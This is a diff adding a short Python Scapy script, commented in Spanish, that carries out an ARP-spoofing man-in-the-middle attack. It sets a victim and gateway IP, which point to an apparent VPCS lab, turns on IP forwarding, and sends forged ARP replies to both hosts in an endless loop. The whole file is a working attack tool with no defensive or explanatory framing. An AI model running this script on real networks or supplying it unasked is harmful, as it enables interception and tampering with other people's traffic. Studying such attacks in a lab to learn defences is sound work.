@@ -1,0 +1,33 @@
+from scapy.all import *
+import time
+
+# VARIABLES A CONFIGURAR
+target_ip = "10.24.14.3"    # IP de la VPCS (Víctima)
+gateway_ip = "10.24.14.1"   # IP del Router (Gateway)
+interface = "eth0"          # Tu interfaz de red
+
+def spoof(target_ip, host_ip):
+    # Forzamos el envío a la MAC de la víctima para que no falle
+    # Si getmacbyip falla, usamos "ff:ff:ff:ff:ff:ff" para inundar
+    v_mac = getmacbyip(target_ip) or "ff:ff:ff:ff:ff:ff"
+    
+    # Creamos el paquete ARP (op=2 es respuesta)
+    # psrc es la IP que queremos suplantar (el Router 10.24.14.1)
+    packet = ARP(op=2, pdst=target_ip, hwdst=v_mac, psrc=host_ip)
+    
+    # Enviamos especificando la interfaz (asegúrate que sea eth0 o la tuya)
+    send(packet, iface="eth0", verbose=False)
+
+# ACTIVAR EL REENVÍO DE TRÁFICO (Crucial para MitM)
+import os
+os.system("echo 1 > /proc/sys/net/ipv4/ip_forward")
+
+print("Atacando...")
+try:
+    while True:
+        spoof(target_ip, gateway_ip) # Engañar a la víctima
+        spoof(gateway_ip, target_ip) # Engañar al router
+        time.sleep(2)
+except KeyboardInterrupt:
+    os.system("echo 0 > /proc/sys/net/ipv4/ip_forward")
+    print("Ataque detenido y forwarding desactivado.")
